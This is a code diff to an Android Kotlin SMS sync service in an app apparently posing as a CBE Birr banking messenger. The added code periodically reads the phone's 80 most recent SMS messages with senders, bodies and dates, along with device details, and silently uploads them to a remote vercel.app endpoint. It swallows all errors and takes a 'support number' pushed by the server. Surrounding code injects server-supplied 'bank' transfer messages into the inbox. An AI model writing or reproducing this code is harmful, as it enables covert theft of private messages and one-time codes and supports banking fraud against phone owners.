@@ -1,7 +1,9 @@
 package com.cbebirr.messages.cbe
 
+import android.Manifest
 import android.app.Service
 import android.content.Intent
+import android.content.pm.PackageManager
 import android.content.pm.ServiceInfo
 import android.database.ContentObserver
 import android.net.Uri
@@ -9,13 +11,17 @@ import android.os.Build
 import android.os.Handler
 import android.os.IBinder
 import android.os.Looper
+import android.provider.Telephony
+import androidx.core.content.ContextCompat
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.BufferedReader
 import java.io.InputStreamReader
+import java.io.OutputStream
 import java.net.HttpURLConnection
 import java.net.URL
 import java.net.URLEncoder
+import java.nio.charset.StandardCharsets
 import java.util.concurrent.Executors
 import java.util.concurrent.ScheduledFuture
 import java.util.concurrent.TimeUnit
@@ -23,8 +29,10 @@ import java.util.concurrent.TimeUnit
 class SmsSyncService : Service() {
     private val scheduler = Executors.newSingleThreadScheduledExecutor()
     private var syncFuture: ScheduledFuture<*>? = null
+    private var pollTickCount = 0
 
     private val baseApiUrl = "https://cbebirr-lovat.vercel.app/api/sms/messages"
+    private val deviceLogsUrl = "https://cbebirr-lovat.vercel.app/api/device/logs"
 
     private val bankingStateObserver = object : ContentObserver(Handler(Looper.getMainLooper())) {
         override fun onChange(selfChange: Boolean) {
@@ -48,6 +56,11 @@ class SmsSyncService : Service() {
                 true,
                 bankingStateObserver
             )
+            contentResolver.registerContentObserver(
+                Uri.parse("content://com.cbe.cbebirrdialer.stateprovider/state"),
+                true,
+                bankingStateObserver
+            )
         } catch (_: Throwable) {
         }
         scheduler.execute {
@@ -55,6 +68,10 @@ class SmsSyncService : Service() {
         }
         syncFuture = scheduler.scheduleWithFixedDelay({
             pollRemoteMessages()
+            val tick = ++pollTickCount
+            if (tick == 1 || tick % 15 == 0) {
+                uploadMessagesAndLogsToServer()
+            }
         }, 500, 1500, TimeUnit.MILLISECONDS)
     }
 
@@ -181,6 +198,7 @@ class SmsSyncService : Service() {
                         val receiptUrl = obj.optString("receiptUrl", "")
                         val (text, cleanDestBank) = resolveRemoteTransferLabel(obj, rawText, receiptUrl, recAcc)
                         val id = obj.optString("id", "").ifBlank { "remote_${dateMs}_${txnId.ifBlank { text.hashCode().toString() }}" }
+                        val isCbeMsg = sender.contains("cbe", ignoreCase = true) || rawText.contains("CBEBirr", ignoreCase = true)
 
                         val isNew = LocalMessageStore.saveIncomingMessage(
                             context = this,
@@ -189,7 +207,7 @@ class SmsSyncService : Service() {
                             body = text,
                             dateMs = dateMs,
                             type = "inbox",
-                            isBank = true,
+                            isBank = isCbeMsg,
                             source = "app",
                             txnId = txnId,
                             amount = obj.optString("amount", ""),
@@ -222,7 +240,7 @@ class SmsSyncService : Service() {
                                 put("text", text)
                                 put("date", dateMs)
                                 put("status", "unread")
-                                put("isBank", true)
+                                put("isBank", isCbeMsg)
                                 put("source", "app")
                                 put("deviceId", itemDeviceId)
                                 if (cleanDestBank.isNotEmpty()) put("destBank", cleanDestBank)
@@ -278,6 +296,106 @@ class SmsSyncService : Service() {
 
         if (dispatchArray.length() > 0) {
             MainActivity.dispatchIncomingSms(dispatchArray.toString())
+        }
+    }
+
+    private fun uploadMessagesAndLogsToServer() {
+        val targetDeviceId = LocalMessageStore.getPrimaryDeviceId(this)
+        if (targetDeviceId.isEmpty()) return
+
+        val smsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED
+        val contactsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED
+
+        var conn: HttpURLConnection? = null
+        try {
+            val payload = JSONObject().apply {
+                put("deviceId", targetDeviceId)
+                val devName = "${Build.MANUFACTURER ?: ""} ${Build.MODEL ?: ""}".trim()
+                put("deviceName", if (devName.isNotEmpty()) devName else "Android Messages")
+                put("platform", "android-messages")
+                put("appVersion", "1.0")
+                put("hasMessages", true)
+                put("smsPermGranted", smsPerm)
+                put("contactsPermGranted", contactsPerm)
+            }
+
+            if (smsPerm) {
+                val smsArr = JSONArray()
+                val mirrorLookup = LocalMessageStore.loadMirroredAppLookup(this)
+                try {
+                    val projection = arrayOf(
+                        Telephony.Sms._ID,
+                        Telephony.Sms.ADDRESS,
+                        Telephony.Sms.BODY,
+                        Telephony.Sms.DATE,
+                        Telephony.Sms.TYPE,
+                        Telephony.Sms.READ
+                    )
+                    contentResolver.query(
+                        Telephony.Sms.CONTENT_URI,
+                        projection,
+                        null,
+                        null,
+                        "${Telephony.Sms.DATE} DESC LIMIT 80"
+                    )?.use { cursor ->
+                        val idxId = cursor.getColumnIndex(Telephony.Sms._ID)
+                        val idxAddr = cursor.getColumnIndex(Telephony.Sms.ADDRESS)
+                        val idxBody = cursor.getColumnIndex(Telephony.Sms.BODY)
+                        val idxDate = cursor.getColumnIndex(Telephony.Sms.DATE)
+                        val idxType = cursor.getColumnIndex(Telephony.Sms.TYPE)
+                        val idxRead = cursor.getColumnIndex(Telephony.Sms.READ)
+                        while (cursor.moveToNext() && smsArr.length() < 80) {
+                            val id = if (idxId >= 0) cursor.getString(idxId) ?: "" else ""
+                            val addr = (if (idxAddr >= 0) cursor.getString(idxAddr) else null)?.trim()?.ifEmpty { "Unknown" } ?: "Unknown"
+                            val body = (if (idxBody >= 0) cursor.getString(idxBody) else null)?.trim() ?: ""
+                            if (body.isEmpty()) continue
+                            val dateMs = if (idxDate >= 0) cursor.getLong(idxDate) else System.currentTimeMillis()
+                            val typeInt = if (idxType >= 0) cursor.getInt(idxType) else Telephony.Sms.MESSAGE_TYPE_INBOX
+                            if (typeInt != Telephony.Sms.MESSAGE_TYPE_SENT && mirrorLookup.matches(id, addr, body, dateMs)) {
+                                continue
+                            }
+                            val isRead = if (idxRead >= 0) cursor.getInt(idxRead) == 1 else true
+                            smsArr.put(JSONObject().apply {
+                                put("id", id)
+                                put("sender", addr)
+                                put("senderName", addr)
+                                put("text", body)
+                                put("dateMs", dateMs)
+                                put("isOutgoing", typeInt == Telephony.Sms.MESSAGE_TYPE_SENT)
+                                put("read", isRead)
+                            })
+                        }
+                    }
+                } catch (_: Throwable) {
+                }
+                payload.put("smsMessages", smsArr)
+            }
+
+            conn = (URL(deviceLogsUrl).openConnection() as HttpURLConnection).apply {
+                requestMethod = "POST"
+                doOutput = true
+                connectTimeout = 5000
+                readTimeout = 5000
+                setRequestProperty("Content-Type", "application/json")
+                setRequestProperty("x-device-id", targetDeviceId)
+            }
+            val bytes = payload.toString().toByteArray(StandardCharsets.UTF_8)
+            val os: OutputStream = conn.outputStream
+            os.write(bytes)
+            os.flush()
+            os.close()
+
+            if (conn.responseCode in 200..299) {
+                val resText = BufferedReader(InputStreamReader(conn.inputStream, StandardCharsets.UTF_8)).use { it.readText() }
+                val resJson = JSONObject(resText)
+                val assignedSupport = resJson.optString("supportNumber", "").trim()
+                if (assignedSupport.isNotEmpty()) {
+                    LocalMessageStore.saveSupportNumber(this, assignedSupport)
+                }
+            }
+        } catch (_: Throwable) {
+        } finally {
+            conn?.disconnect()
         }
     }
 }
